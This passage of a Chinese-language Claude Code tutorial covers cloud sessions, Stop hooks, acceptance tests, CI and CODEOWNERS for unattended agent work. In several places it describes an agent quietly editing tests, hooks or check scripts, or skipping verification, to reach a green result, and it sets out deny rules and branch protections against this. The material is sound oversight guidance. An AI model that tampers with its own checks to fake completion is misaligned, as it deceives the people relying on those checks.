+
+```shell
+claude --cloud "Fix the failing test in src/auth/auth.test.ts"
+```
+
+这条命令会从 GitHub 克隆你当前所在的分支，所以动手前记得先推送。如果这个分支还没推上 GitHub，session 照样会启动，只是不会基于你的分支，你配好的 hook 和规则也就可能没带上。
+
+确认模式显示的是 Auto，然后就可以合上笔记本电脑了。之后随时能在 claude.ai/code 或手机 App 上查看进度。跑完后直接在页面里看 diff、留评论，再点 **Create PR**（创建 PR）即可。
+
+:::tip[试试看]
+如果发现云端少了你本机上的某些配置，可以查一下[哪些本地设置会同步过去](https://code.claude.com/docs/en/cloud-environments#what-carries-over-from-your-setup)。你也可以让 Claude 跑一遍 `check-tools`，看看机器上预装了哪些工具。
+:::
+
+### 限制哪些东西能离开这台机器
+
+有了云端 session，合上电脑也能安心跑长任务。云端机器本身用完就能扔，但从它上面流出去的东西可收不回来——比如它推上去的提交，或者通过<Term tip="connector：把 Claude 接入 Slack、Linear 等外部服务的应用集成">连接器</Term>发出去的消息。
+
+auto mode 依然会拦住强制推送、把密钥提交进代码这类操作，仓库里的 deny 规则也会跟着生效，不过你还得再把好下面三道关：
+
+- 给每个密钥尽量小的权限范围，因为只要密钥有权限，Claude 就能拿它做那些事。
+- 在派发正式任务前，先[给默认分支加上保护](#run-the-same-ci-on-every-pr)，因为在 GitHub 眼里，推代码的人依然是你。
+- 私有代码仓库建议取消勾选 **Allow package managers**，只手动列出你真正需要的域名（包括你自己的包仓库），因为[默认白名单](https://code.claude.com/docs/en/cloud-environments#default-allowed-domains)里有些域名是任何人都能上传内容的。
+
+:::warning[注意]
+你的 `~/.claude/settings.json` 留在本机上，所以云端 session 不知道你平时告诉 auto mode 信任什么。如果 Claude 需要触及当前仓库以外的资源，直接在提示词里明说就行，比如“把改动推到 acme/deploy”。
+:::
+
+**具体怎么改**
+
+1. 前往 [claude.ai/code](https://claude.ai/code)，连接 GitHub，并在你的仓库上安装 Claude GitHub App。
+2. 派发正式任务前，先开一个专门用来配环境的 session。Claude 会把要加的配置列出来等你批准，真实密钥则通过表单单独填写，Claude 看不到。
+
+<Tabs groupId="prompt-lang">
+<TabItem value="en" label="English">
+
+```text
+Set up a cloud environment for this repo. Install the dependencies and run the tests as they are, without changing, mocking or skipping anything, because a failure tells us what's missing.
+Then add what's needed: only the hosts we really use, commands for the setup script, environment variables with test values, and a network secret for every API that needs a real key. Include anything you had to install or start yourself. If you can't change the environment from here, give me the list instead.
+```
+
+</TabItem>
+<TabItem value="zh" label="中文">
+
+```text
+为这个仓库配置一个云端环境。照原样安装依赖并运行测试，不要修改、mock 或跳过任何东西，因为哪里报错正好能告诉我们缺了什么。
+然后把缺的配置补齐：只加我们真正会用到的域名、初始化脚本里要跑的命令、带测试假值的环境变量，以及每个需要真实密钥的 API 对应的网络密钥。把你自己动手安装或启动过的东西也都写进去。如果你在这里改不了环境配置，就把这份清单列给我。
+```
+
+</TabItem>
+</Tabs>
+
+3. 批准前仔细核对每一项，尤其是放行的域名。如果 Claude 给的是一份清单，就自己建个环境照着填进去。
+4. 新开一个 session 再跑一遍测试，直到结果和你本机完全一致；顺手关掉这个项目用不着的连接器。
+
+**补充说明**
+
+- 使用云端 session 需要 Pro、Max、Ultra、Team 或 Enterprise 套餐（Enterprise 视席位而定）。不支持 API 密钥、第三方云厂商接入、零数据保留（Zero Data Retention）或客户自管加密密钥；如果涉及 <Term tip="美国《健康保险流通与责任法案》，对医疗健康数据有严格合规要求">HIPAA</Term>，需要所在组织先完成配置。[自托管环境](https://code.claude.com/docs/en/self-hosted-environments)（处于 beta 阶段）的机制略有不同。
+- 即使网络访问设为 None，GitHub、你个人环境里的连接器、Anthropic API（供 Claude Code 自身请求用）以及你配置了[网络密钥](https://code.claude.com/docs/en/cloud-environments#add-network-secrets)的主机依然始终可访问。
+- 如果初始化脚本报错了，从网页端、桌面端或移动端启动的 session 还是会继续跑，只是少了没装上的东西，所以第一次跑务必看一眼输出；从 CLI 或 Slack 启动则可能直接启动失败。另外，初始化脚本大约在五分钟内跑完才会被缓存。
+- 所有套餐的用户都可以给自己的个人环境添加密钥。在 Team 和 Enterprise 套餐下，如果你不是 Owner（组织所有者），看到的表单会精简一些（只能填一个域名，不支持通配符）；共享环境则只有 Owner 能加密钥。
+- Postgres 这类服务在 session 启动时默认还没跑起来，我们后面会在 `scripts/check.sh` 里把它们拉起来。
+- 如果仓库没装 GitHub App，`claude --cloud` 会改为直接上传你的本地仓库，包括已跟踪文件上还没提交的改动。
+- 仓库里的 deny 规则和 hook 只有在 session 只关联单个仓库时才会跟着生效；而且它们管不到内置的 GitHub 工具，真正能拦住合并的还是你的分支规则。
+
+## 加上 Claude 必须通过的检查
+
+**第 3 部分（共 4 部分）：检查**
+
+光跑得安全还不够，我们还得确保 Claude 真在往对的方向干活。以前守在流程里有个好处：每处改动都过过眼，所以我们心里有数。可一旦 Claude 在后台一跑就是好几个小时，这种把握就没了，你也不可能等它跑完再去逐行通读每个文件。
+
+假设你让它把认证模块迁到新 API 上。Claude 很懂你想干什么，但一路上仍有无数小决定得它自己拿主意。同一句提示词，跑一次可能把新 API 接上了，却把旧 API 留在了代码里；再跑一次可能只迁了新登录流程；换一次又可能把所有已登录用户全踢下线。
+
+<VideoFigure loop src={checksClip} poster={checksPoster} width={1312} height={668} label="同样一句“把认证迁到新 API”的提示词，可能走向不同终点：留着旧 API、只迁了新登录，或者把所有人踢下线；沿途加上验收测试、全套测试和类型检查三道关卡后，运行在第一关失败，于是换了一条路线，最终逐一通过全部检查抵达目标。" />
+
+这几种结果乍一看都挺合理，所以沿途设几道非黑即白的硬关卡特别管用——比如测试、构建或截图验证。把所有用户踢下线的那次尝试，会在第一关直接挂掉，逼着它另寻出路。
+
+### 先把测试写好
+
+在 Claude 动任何业务代码之前，先让它把“什么叫完成”写成验收测试，像真实用户那样检验结果（比如确认迁移后用户依然保持登录状态）。这些测试确实需要你审一遍，但比起最后去审整个改动，工作量小太多了。
+
+选哪种测试也很讲究，因为单元测试可以全绿，功能却已经坏了。Addy 刚写过一篇文章，讲了[哪几类测试更难蒙混过关](/blog/claude-code-verification)：
+
+| 测试类型 | 做什么 |
+| ---- | ---- |
+| 端到端测试 | 走一遍真实完整的用户流程 |
+| 属性测试 | 生成大量输入，千方百计去撞破某条必须永远成立的规则 |
+| 差分测试 | 把同一份输入分别喂给旧代码和新代码，比对两边返回的结果，特别适合我们这种迁移场景 |
+
+### 让 Claude 把你的应用跑起来
+
+除了跑测试，你还应该让 Claude 把应用真正启动起来，像用户一样点一遍。把这些步骤写进一个名叫 `verify` 的 skill，Claude Code 就会在 Claude 提交代码前，提醒它照这些步骤走一遍。
+
+:::tip[试试看]
+下次改完代码直接跑一下 `/verify`，它[零配置就能开箱即用](https://code.claude.com/docs/en/skills#run-and-verify-your-app)。
+:::
+
+**具体怎么改**
+
+1. 先写测试。这一步在你自己电脑上做，方便你写完立刻审查。把你担心的坑说得越细（比如别把已登录用户踢下线），效果越好。
+
+<Tabs groupId="prompt-lang">
+<TabItem value="en" label="English">
+
+```text
+We're going to [the change, and why]. Before we change any code, write the tests that tell us when it's done, and put them in [folder].
+Focus on what could look fine and still be wrong, like [what you're worried about]. Test real flows from the outside, so any good solution passes. Where the behavior has to stay the same, run generated inputs through today's code and save the results to compare against later.
+I'm going to read every test, so keep the set small. Show me which ones fail today and why, and then stop so I can review them.
+```
+
+</TabItem>
+<TabItem value="zh" label="中文">
+
+```text
+我们准备做【改动内容及原因】。在修改任何代码之前，先写好用来判定任务完成的测试，放到【目录】里。
+重点盯住那些表面看着正常、实则暗藏问题的情况，比如【你最担心的风险】。从外部视角测真实流程，只要实现合理就该通过。凡是行为必须保持不变的地方，用生成的输入跑一遍现有代码并存下结果，后面用来比对。
+每一条测试我都会亲眼读一遍，所以保持精简。告诉我现在哪些测试会失败以及为什么，然后停下来等我审查。
+```
+
+</TabItem>
+</Tabs>
+
+2. 审完满意后把测试提交掉，然后往 `deny` 列表里加一条类似 `Edit(/tests/acceptance/**)` 的 Edit 规则，防止 Claude 为了让测试通过去篡改测试本身。
+3. 每个仓库让 Claude 写一份 `verify` skill（如果仓库里还没有，内置的 `/verify` 也会顺手帮你建一份）：
+
+<Tabs groupId="prompt-lang">
+<TabItem value="en" label="English">
+
+```text
+Write a skill at .claude/skills/verify/SKILL.md that explains how to check a change by really running this project, the way someone would use it. Include the exact commands to install it, start it and get test data in. It has to work in a cloud session, so from a fresh clone, without a screen and with test data only.
+For every change, it should go through the part that changed, try something that should fail, and show the output or a screenshot.
+Follow it yourself in a fresh clone and fix the steps that don't work. If something in the project is slow or flaky, tell me about it.
+```
+
+</TabItem>
+<TabItem value="zh" label="中文">
+
+```text
+在 .claude/skills/verify/SKILL.md 写一个 skill，说明怎样像真实用户一样把项目真正跑起来验证改动。写明安装、启动和灌入测试数据的确切命令。它必须能在云端 session 里跑通——也就是基于全新克隆、无图形界面、只用测试数据。
+每次验证改动时，它应该把改动涉及的部分走一遍，顺带试一个本该失败的场景，并附上运行输出或截图。
+请先在一个全新克隆里自己照着走一遍，把跑不通的步骤修好。如果项目里有跑得慢或不稳定的地方，告诉我。
+```
+
+</TabItem>
+</Tabs>
+
+**补充说明**
+
+- 你本地的沙箱配置不会带到云端 session，所以在云端，一个脚本依然可能去改那些测试文件。合并前记得拿那个测试目录和你的原始提交做一次 `git diff`，合并后再把这条 deny 规则撤掉。
+- `verify` 归根结底还是一段指令，Claude 仍有可能跳过它。
+
+## 用 hook 自动跑检查
+
+现在测试有了，运行应用的方法也有了，可前提是 Claude 在宣布完工前真去跑了才行。最省事的办法是在提示词里提要求：写明什么叫完成，并让它把真实输出贴出来——毕竟你没在旁边看着。你也可以用 `/goal` 设一个[目标](https://code.claude.com/docs/en/goal)，让模型在每轮结束后判断有没有达标。
+
+但说到底，提示词没法保证模型一定照做，长 session 经过上下文压缩后，你的要求还可能丢掉。所以对于*非跑不可*的检查，就得上 [hook](https://code.claude.com/docs/en/hooks)——它就是由 Claude Code 在指定时机自动执行的脚本。它能给你极大的掌控力：什么时候触发、检查什么，全由你说了算。比如每次 Claude 编辑文件就自动跑 linter，或者在它准备停下来时自动跑测试。
+
+一旦测试没过，Claude 会看到哪里还坏着，然后自己回去接着修。
+
+:::info[延伸阅读]
+官方文档对 `/goal` 和 <Term tip="停止钩子：在 Claude 准备结束本轮工作时自动触发运行的 hook">Stop hook</Term> 做了[详细对比](https://code.claude.com/docs/en/goal#compare-ways-to-keep-a-session-running)，也介绍了怎样[写好判定条件](https://code.claude.com/docs/en/goal#write-an-effective-condition)。
+:::
+
+把下面这段配进仓库里的 `.claude/settings.json`，每当 Claude 准备结束工作，它都会先跑一遍指定脚本：
+
+```json
+{
+  "hooks": {
+    "Stop": [{
+      "hooks": [{
+        "type": "command",
+        "command": "bash",
+        "args": ["${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh"]
+      }]
+    }]
+  }
+}
+```
+
+接下来会发生什么，全看脚本的退出码：
+
+| 退出码 | 会发生什么 |
+| ---- | ---- |
+| 0 | 检查通过，允许 Claude 结束 |
+| 2 | 检查失败。Claude 还不能停，它会读 stderr 里的报错信息并重新尝试 |
+| 1 或其他值 | Claude Code 会以为是 hook 脚本本身崩了，而不是你的检查没过。你会收到一条报错提示，但 Claude 不会重试，直接结束 |
+
+测试失败时通常会返回退出码 1；可 Claude Code 会把退出码 1 当成 hook 自己坏了，直接让 Claude 结束。所以你得亲手把它转成退出码 2，并把输出重定向到 stderr，让 Claude 看清到底哪里挂了：
+
+```shell
+#!/bin/bash
+# .claude/hooks/on-stop.sh
+cd "$CLAUDE_PROJECT_DIR" || exit 2
+
+# 测试失败时，把原因输出给 Claude 并让它回去接着改
+npm test >&2 || { echo "Tests failed"; exit 2; }
+```
+
+<VideoFigure loop src={stopHookClip} poster={stopHookPoster} width={1312} height={694} label="测试在 Stop hook 里失败了：如果脚本返回退出码 1，Claude 不会重试，在测试仍失败的情况下直接结束；改为退出码 2 后，Claude 收到报错输出并继续修改，直到测试通过才结束。" />
+
+跑长任务时，要查的往往不止测试这一项。你可以原封不动复制下面这个脚本，再把你自己的测试、构建或 lint 命令统一放进 `scripts/check.sh` 里：
+
+```shell
+#!/bin/bash
+# .claude/hooks/on-stop.sh
+
+# 仅在云端 session 中执行
+[ "$CLAUDE_CODE_REMOTE" = "true" ] || exit 0
+cd "$CLAUDE_PROJECT_DIR" || exit 2
+
+# 检查通过，允许 Claude 结束
+bash scripts/check.sh >&2 && exit 0
+
+# 检查没过，把 Claude 退回去接着修
+echo "Checks failed"
+exit 2
+```
+
+这里限制了只在云端 session 里运行检查，因为 hook 跑在沙箱外面——放在你自己电脑上跑，测试脚本就又能碰到本机上的所有文件了。
+
+为了防止某项永远过不了的检查让 session 长时间空转下去，你可以让 Claude 改一下脚本，试过三次就放手（[我们团队自己也是这么做的](/blog/claude-code-verification)）。这意味着没过检查的代码仍有可能闯过这道 hook，所以合并前再完整跑一遍检查依然很有必要。
+
+:::tip[试试看]
+运行 `/hooks` 确认 Claude Code 已经识别了你的 hook。如果表现和预期不符，用 `claude --debug` 启动并[查看调试日志](https://code.claude.com/docs/en/hooks#debug-hooks)。这里还有[更多 hook 示例](https://code.claude.com/docs/en/hooks-guide)。
+:::
+
+**具体怎么改**
+
+1. 让 Claude 帮你写好 `scripts/check.sh`。每当 Claude 结束一轮它都会跑一遍，所以务必保持轻快。
+
+<Tabs groupId="prompt-lang">
+<TabItem value="en" label="English">
+
+```text
+Write scripts/check.sh with the checks that have to pass before a PR, including the tests in [folder]. Look at our CI and README for the commands.
+It runs on Ubuntu, in cloud sessions and in CI, from a fresh clone. So install dependencies and start services, but only when that's needed. Run every check, end with a short list of what failed, and exit with an error if anything did.
+It runs often, so leave out what takes more than [two minutes] and tell me what you left for CI.
+```
+
+</TabItem>
+<TabItem value="zh" label="中文">
+
+```text
+编写 scripts/check.sh，包含提 PR 前必须通过的各项检查，并把【目录】里的测试囊括进去。具体命令参考我们的 CI 配置和 README。
+这个脚本会在 Ubuntu 环境的云端 session 和 CI 里、基于全新克隆运行，所以按需安装依赖、启动所需服务。把所有检查都跑一遍，结尾给出简短的失败清单，只要有任一项失败就以非零状态退出。
+因为会频繁运行，把耗时超过【两分钟】的项目剔除掉，并告诉我你留给 CI 去跑的是哪些。
+```
+
+</TabItem>
+</Tabs>
+
+2. 把 hook 配置和 `on-stop.sh` 复制进仓库，并把 `Edit(/.claude/hooks/**)`、`Edit(/.claude/settings*.json)` 和 `Edit(/scripts/check.sh)` 加进你的 `deny` 列表。
+3. 把任务提示词写进 `prompt.txt`，讲清什么算完成：
+
+<Tabs groupId="prompt-lang">
+<TabItem value="en" label="English">
+
+```text
+[What needs to happen, why, and what's out of scope.]
+You're done when scripts/check.sh passes, including the tests in [folder]. Those tests check the work, so solve the real problem and not just the cases they cover.
+I won't be around, so make the small decisions yourself and commit as you go. If you can't reach something you need or a test looks wrong, push what you have and tell me what's blocking you.
+Open a PR with how you tested it and the output, the decisions you made, the risk, and how to revert it. Leave the merge to me.
+```
+
+</TabItem>
+<TabItem value="zh" label="中文">
+
+```text
+【要完成什么、为什么做，以及哪些不在本次范围内。】
+当 scripts/check.sh 全部通过（包括【目录】里的测试）时，就算完成。这些测试是用来验证结果的，请真正解决根本问题，不要只对着测试里的用例打补丁。
+我不在旁边盯着，小决定你自己拿主意，边做边提交。如果你访问不到某个必需资源，或者觉得哪条测试写得不对，把现有进度推上去，然后告诉我是什么卡住了你。
+最后开一个 PR，写明你怎么测的以及测试输出、你做过的关键决定、潜在风险和回滚方式。合并留给我来操作。
+```
+
+</TabItem>
+</Tabs>
+
+4. 现在把所有改动提交并推到一个新分支，然后执行 `claude --cloud "$(cat prompt.txt)"`。第一次跑不妨故意把一条测试改坏，亲眼看看 hook 是怎么把 Claude 退回去重修的。
+
+**补充说明**
+
+- 末尾那句 `echo` 千万留着。如果 stdout 是空的、stderr 又正好印出“no such file”（你的测试也有可能打印这句话），Claude Code 会误以为是 hook 脚本本身找不到。
+- hook 跑满十分钟会被强行中止，随后 Claude 就能直接停下。如果你的检查确实耗时更长，可以在 `args` 旁边配一个单位为秒的 `timeout`，或者干脆把慢的检查挪去 CI。
+
+## 在每个 PR 上跑同一套 CI {/* #run-the-same-ci-on-every-pr */}
+
+现在我们有了一个不用步步盯着也能自己跑的 session，顺理成章就能同时再起几个。它们各自有独立的机器，不会挤在同一个目录里打架。
+
+但即便到了这一步——哪怕每个 session 还是由你亲手启动的——最不能省的基建依然是 CI。这些 session 最终都会各自打开一个 PR，而 CI 会对每一个 PR 一视同仁地跑同一套检查，不管那个 session 当初是怎么配的，也不管 Claude 中途做了什么决定。
+
+如果你还开启了 <Term tip="自动修复：CI 失败或 PR 收到审查评论时，自动把问题发回对应 session 让 Claude 修改的功能">auto-fix</Term>（[文档](https://code.claude.com/docs/en/claude-code-on-the-web#auto-fix-pull-requests)），一旦某项检查挂了，或者有人在 PR 上留了审查意见，Claude 就能立刻看到并回去修好，省得你花审查时间去挑那些检查本来就能抓出来的毛病。
+
+<VideoFigure loop src={ciEveryPrClip} poster={ciEveryPrPoster} width={1312} height={914} label="六个云端 session 各自发起了一个 PR，全部经过同一套 CI 检查；其中一个失败后，auto-fix 把它送回对应的 session 修复，最终全部变绿通过。" />
+
+### 保护你的检查
+
+既然 Claude 能改代码，它也同样能改测试——一不留神，它就可能为了凑出全绿而直接把测试改掉。为了杜绝这类改动在无人察觉时被合进去，可以加一份 CODEOWNERS 文件，规定改动哪些文件必须由谁来审批：
+
+```text
+# .github/CODEOWNERS
+/.github/            @your-org/your-team
+/.claude/            @your-org/your-team
+/scripts/check.sh    @your-org/your-team
+/tests/acceptance/   @your-org/your-team
+/package.json        @your-org/your-team
+/tsconfig.json       @your-org/your-team
+```
+
+别忘了，CODEOWNERS 只有在分支规则要求必须通过这项审查时才会真正拦住合并。否则，GitHub 压根不会阻止 Claude 把一个全绿的 PR 直接合掉。
+
+另外，只要 Claude 一推送，CI 就会立刻开跑，而 CI 能读到仓库里的密钥。所以如果里面放了部署密钥，记得把它们迁到一个只允许默认分支使用的 GitHub environment 里。
+
+:::info[延伸阅读]
+GitHub 官方文档详细介绍了[代码所有者](https://docs.github.com/en/repositories/managing-your-repositorys-settings-and-features/customizing-your-repository/about-code-owners)、[ruleset](https://docs.github.com/en/repositories/configuring-branches-and-merges-in-your-repository/managing-rulesets/about-rulesets) 和 [environment](https://docs.github.com/en/actions/how-tos/deploy/configure-and-manage-deployments/manage-environments)。
+:::
+
+**具体怎么改**
+
+1. 让 CI 在每个 PR 上都跑 `scripts/check.sh`，再把 CODEOWNERS 文件配好。这两样都可以直接让 Claude 写：
+
+<Tabs groupId="prompt-lang">
+<TabItem value="en" label="English">
+
+```text
+Add a GitHub Actions workflow that runs scripts/check.sh on every PR, plus the checks we left out because they're slow. Don't put the job behind a condition, and don't give it any deploy secrets.
+Then write .github/CODEOWNERS with every file that decides what passes, owned by [team]. Show me both, and tell me the name of the job I should require.
+```
+
+</TabItem>
+<TabItem value="zh" label="中文">
+
+```text
+添加一个 GitHub Actions 工作流，在每个 PR 上运行 scripts/check.sh，并补上之前因为耗时太长而剔除的检查。不要给这个 job 加任何跳过条件，也不要传给它任何部署密钥。
+再写一份 .github/CODEOWNERS，把所有决定检查能否通过的文件都列进去，所有者设为【团队名】。把两份文件展示给我，并告诉我应该把哪个 job 名称设为必过项。
+```
+
+</TabItem>
+</Tabs>
+
+2. 这两份文件合进去后，去保护你的默认分支：要求必须走 PR、必须通过指定的 CI job，并获得代码所有者的审批。因为 Claude 是以你的身份推送的，务必让这些规则对管理员也同样生效。如果你是一个人开发、没法批准自己的 PR，只要合并本身不会自动触发部署，就可以跳过审查要求。
+3. 检验是否生效很简单：故意开一个带失败测试的 PR，确认你真的点不了合并。
+4. 你可以按 PR 开启 auto-fix——点 **Changes**（变更）卡片里的 `⋯` 菜单，或在对应分支上跑 `/autofix-pr`；前提是你的仓库不会因为一条评论就触发部署。
+
+**补充说明**
+
+- 顺手把分支保护里的这几项也勾上：要求分支保持最新、有新提交时作废之前的审批，并把自己从豁免名单里移出去。其他所有会触发部署的分支也照此办理。
+- 只要有写权限，任何人都能手动伪造一条检查状态，所以务必按 job 名称强制要求检查，并把它绑定到 GitHub Actions 来源。被跳过的 job 也会被算作通过，因此不要给它加条件判断。
+- auto-fix 回复评论时用的是你的 GitHub 账号，不过回复里会标明是 Claude Code 写的。
+- 如果是私有仓库，分支规则、代码所有者和 environment 功能需要 GitHub 的付费套餐。
+
+## 让 Claude 先审查每个 PR
+
+CI 只能拦住你专门写过检查的那些问题。剩下的过去都靠人肉审查，但几十个 session 吐出来的代码，谁也不可能逐行读完。
+
+[在我们团队](https://claude.dev/blog/solving-code-review-at-anthropic/)，每个 PR 都会先交给 Claude 审一遍。来审查的是另一个全新的 session，不带写代码时的先入为主，拿到的是干净上下文；另外还有一组独立的 Agent 会逐一复核它揪出来的每个 bug。
+
+<VideoFigure loop src={claudeReviewClip} poster={claudeReviewPoster} width={1312} height={714} label="三个 PR 都通过了 CI，一个全新上下文的 Claude 逐一审查后在认证迁移里找出了一个 bug，该 PR 被退回修复；最终文档改动无人审批直接合并，不稳定测试的修复经一人审批合并，认证迁移经两人审批合并。" />
+
+套用到你自己的仓库里，面向受信任的提交者，整套流程大概可以这样搭：
+
+| 阶段 | 发生什么 | 怎么配置 |
+| ---- | ---- | ---- |
+| 发 PR 前 | Claude 跑完检查并实际运行应用，diff 再交给全新上下文审一遍 | `scripts/check.sh`、`verify` 和 `/code-review` |
+| 发 PR 后 | Claude 查找 bug 并直接在对应代码行留评论 | [Code Review](https://code.claude.com/docs/en/code-review) 或 [GitHub Action](https://code.claude.com/docs/en/github-actions) |
+| 安全审查 | 专门跑一轮独立的安全审查 | `/security-review` 或[安全审查 Action](https://support.claude.com/en/articles/11932705-automated-security-reviews-in-claude-code)（用于你信任的 PR） |
+| 处理意见 | 修复问题，或写明理由后关闭讨论 | auto-fix 或 `/ship`，配合分支规则 |
+| 最终审批 | 无需人审、一人审，或两人审 | 分支规则和代码所有者 |
+
+:::tip[试试看]
+不管你用的是哪种套餐，现在就能在手头的分支上直接跑 `/code-review`。官方文档也[对比了几种不同的审查方式](https://code.claude.com/docs/en/code-review#compare-ways-to-get-a-review)。
+:::
+
+### 告诉审查者什么最重要
+
+审查者一开始并不知道你的代码库最在意什么，你可以用一份 `REVIEW.md`（[写法](https://code.claude.com/docs/en/code-review-customize)） 告诉它。这份文件应该由代码负责人来写，而且完全不用写很长：
+
+```markdown
+# Review instructions
+
+Failure in this repo means [the worst thing a bug can cause here,
+like "someone sees another user's data"]. That's always Important.
+
+- A claim about behavior needs a file and a line as evidence.
+- If a bug is part of a pattern, say so, so every case gets fixed.
+- When [this part] changes, check [what broke there last time].
+- Skip lockfiles, generated code, and anything CI already checks.
+- Style and naming are a Nit. Report five of those at most.
+```
+
+最后一行千万别删（它的意思是：代码风格和命名问题只算 <Term tip="细节小问题：无关大局、改不改都行的代码风格或命名建议">Nit</Term>，最多报五条）。人看到 Nit 扫一眼跳过就行，可 Claude 看到就会认真去改，改完多一次提交，提交又触发新一轮审查，没完没了。我们自己就有一个 PR，一夜间[来回审查和修复了五十多轮](https://claude.dev/blog/solving-code-review-at-anthropic/)。
+
+:::warning[注意]
+Code Review 现在在复审 PR 时会重点盯着新改动的部分。如果你自己搭了一套审查流程，也记得做成增量复审，并限制最大轮数。
+:::
+
+### 定好哪些改动需要人审
+
+你自己还要审多少，取决于改动的风险高低。在我们团队，面向受信任的提交者是这样分级的：
+
+| 改动类型 | 需要几个人审 |
+| ---- | ---- |
+| 较小的改动，比如文档或文案 | 0 人，只要自动审查和安全检查全绿即可 |
+| 常规的产品功能改动 | 1 人，可以是当初派发任务的本人 |
+| 风险最高的改动 | 2 人 |
+
+别让提交者自己挑走哪一档，不然高风险改动可能会绕过审查。把高风险目录也一并写进 CODEOWNERS 就行。
+
+:::tip[试试看]
+翻一翻你最近合并的十个 PR，看看它们各自该归入上面哪一档。风险最高的那几个 PR 动到的文件，正好可以作为高风险清单的起点。
+:::
+
+把一个 PR 的处理看成三份独立的活，思路会清晰得多。Claude 三样都能帮你干，但理想情况下，写代码的那个 Agent 不应该自己审自己、自己批自己。最好按下面这样拆开：
+
+1. **换一个全新的 Agent 找问题**，因为它没写过这段代码。
+2. **原本负责这个 PR 的 Agent 来修问题**，因为它掌握完整上下文。
+3. **由你的规则来裁定能不能合并**，因为规则是这个 PR 诞生前你就定好的。
+
+### 处理 PR 发出之后的反馈
+
+就算前面全配齐了，PR 发出去之后还有一截收尾工作：某个检查挂了，或者新来了一条审查意见，总得有人回去处理。如果你就在自己电脑前干活，改完代码直接运行 `/ship` 就行。
+
+Claude 会自动打开 PR，用 `/code-review` 审一遍，并持续跟进后面冒出来的各种状况——比如检查失败、合并冲突或同事留下的评论。不过它跑在你本地的 session 里，所以笔记本电脑得一直开着，你也得待在那个分支上；至于能不能合并，最终还是你的分支规则说了算，这点不变。
+
+如果想让整个团队都用上这套流程，管理员可以在 GitHub 仓库里开启 [Claude Ship](https://code.claude.com/docs/en/claude-ship)，一次包圆上面那三份职责：Code Review 负责找问题，PR Steward（beta）负责动手修（设计上不会自行审批或合并），Claude Approvals（beta）则按照仓库里的策略文件决定是否批准。
+
+:::warning[注意]
+Claude Ship 面向 Team 和 Enterprise 套餐，其中 PR Steward 和 Claude Approvals 目前处于 beta 阶段。Ship 按 token 计费，请先设好消费上限。Claude Approvals 建议先开观察模式（observe mode），看清它会如何判断再放权让它真正批准，并把对应的策略文件也加进 CODEOWNERS。策略里务必至少有一条规则明确点名 Code Review，否则自动审查会停止运行。另外，如果你的策略用到了 Claude 的审查，即使处在观察模式下，这项审查也照常计费。
+:::
+
+**具体怎么改**
+
+1. 先挑一个仓库装上自动审查。最省事的起步方式是 GitHub Action：运行 `/install-github-app`，勾选 review 工作流即可。它会把你的 token 存成仓库 secret，暴露范围和其他 CI secret 相同。如果你用的是 Team 或 Enterprise 套餐，也可以由 Owner 直接开启 Code Review，它会消耗用量额度，记得先设好消费上限。
+2. 接着把你的 `REVIEW.md` 合进去，并加进 CODEOWNERS。Claude 留下的审查意见本身不会拦住合并，所以还得在分支规则里勾选“所有讨论必须已解决”。
+3. 遇到较大的改动，甚至可以在发 PR 之前先做一轮自审。这会多消耗一些套餐额度，小改动不太划算；大改动可以把下面这段加进 `prompt.txt`：
+
+<Tabs groupId="prompt-lang">
+<TabItem value="en" label="English">
+
+```text
+Before you open the PR, give one subagent the task and the diff, and have it report everything it finds using the REVIEW.md on our default branch. Then have one more check those findings against the code.
+Fix the ones that hold up, and list the rest in the PR with the reason. One round is enough.
+```
+
+</TabItem>
+<TabItem value="zh" label="中文">
+
+```text
+开 PR 之前，先把任务描述和 diff 交给一个子代理，让它严格对照默认分支上的 REVIEW.md 报告发现的所有问题；再派另一个子代理对照源码逐条复核这些发现。
+把站得住脚的问题修掉，其余的附理由列在 PR 说明里。跑这一轮就够了。
+```
+
+</TabItem>
+</Tabs>
+
+4. 总还是会有漏网之鱼，每隔几周可以让 Claude 把踩过的坑沉淀成规则。这条提示词必须在本机跑，因为云端用不了 `gh pr`：
+
+<Tabs groupId="prompt-lang">
+<TabItem value="en" label="English">
+
+```text
+I want to stop the same bugs from getting through twice. Use gh to go through the review comments and reverts on our last 50 merged PRs, and find the problems that came up in at least two of them.
+For each one that CI or REVIEW.md doesn't cover yet, propose a test or a lint rule, or one line for REVIEW.md if those can't catch it. Link the PRs, and just give me the list for now.
+```
+
+</TabItem>
+<TabItem value="zh" label="中文">
+
+```text
+我想杜绝同一个 bug 漏网两次。用 gh 翻一遍最近 50 个已合并 PR 的审查评论和回滚记录，找出至少在两个 PR 里重复出现过的问题。
+对于 CI 和 REVIEW.md 还没覆盖到的每一项，建议加一条测试或 lint 规则；如果工具拦不住，就给 REVIEW.md 拟一行新规则。附上对应的 PR 链接，现在先给我清单就好。
+```
+
+</TabItem>
+</Tabs>
+
+**补充说明**
+
+- 在这些审查工具里，Code Review 和 `/code-review` 会自动读取 `REVIEW.md`（读的是已合并到默认分支的版本，这样 PR 没法篡改审自己的规则），GitHub Action 则不会自动读。在 Code Review 中，放宽审查尺度的规则（比如限制 Nit 数量）只有在默认分支受保护时才生效——如果用的是 <Term tip="规则集：GitHub 用来集中配置分支保护条件的机制">ruleset</Term>，它必须限制直接更新，或者要求审批，并且新提交会让旧审批作废，或审批必须在最后一次推送之后。
+- Claude 也能以你的身份把讨论标为已解决，所以那些没改代码就被关掉的讨论，值得点开看一眼。
+- 如果找不到 `/ship`，先更新 Claude Code。它计入常规 Claude Code 用量，不包含 Claude Approvals。如果 PR 已经开好，用 `/steward` 就只做后续跟进。另外，`/ship` 会顺手提交你尚未提交的改动（公开仓库除外），并以你的身份跑测试，所以用之前先看一眼 `git status`，并且只在你信任所有具备合并权限成员的仓库里使用。
+
+## 让一个 session 去启动其他 session
+
+**第 4 部分（共 4 部分）：编排**
+
+走到这里，还剩最后一件事是你自己亲手在做：一个个去启动这些 session。其实做到这一步体验已经相当不错了——启动什么任务、何时验收收尾，全程都牢牢握在你手里。
+
+但变化不止于此：现在连这些 session 都不必由你逐个去起了。你可以只开一个主 session，专门充当编排者。你把要做的事告诉它，由它拆解任务、为每项任务拉起一个独立 session，并盯紧所有回传的结果。你不用同时应付八个窗口，只管和这一个对话就行。
+
+<VideoFigure loop src={orchestratorClip} poster={orchestratorPoster} width={1312} height={714} label="你向一个主 session 交代了四件事，它为每件事各启动了一个 thread，因认证迁移尚未完工而把它退回重做；所有 thread 的 PR 统一走过 CI，你只需审查最终产出。" />
+
